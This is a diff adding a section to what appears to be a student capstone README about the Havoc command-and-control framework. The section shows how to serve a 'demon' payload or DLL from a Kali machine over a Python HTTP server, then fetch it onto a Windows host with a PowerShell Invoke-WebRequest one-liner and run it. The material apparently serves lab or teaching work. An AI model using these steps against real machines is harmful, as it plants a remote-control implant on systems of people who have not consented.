@@ -60,3 +60,20 @@ If the dll is executed successfully you will see this:
 ![image](https://github.com/Duncanqwe/Capstone/assets/70866959/1cb000df-64b7-4ee4-82a5-f57f3bc231b0)
 
 > Kali/Havoc POV
+
+## Moving files with http server
+
+On kali box, cd to the demon or dll file, then run this
+```
+sudo python3 -m http.server 8080
+```
+
+On Windows machine run the follow powershell one liner
+```
+Invoke-Webrequest -URI http://<kali ip>:8080/demon.exe -OutFile <demon payload> or <dll file>
+```
+
+If it is an exe file
+```
+.\<exe file>
+```
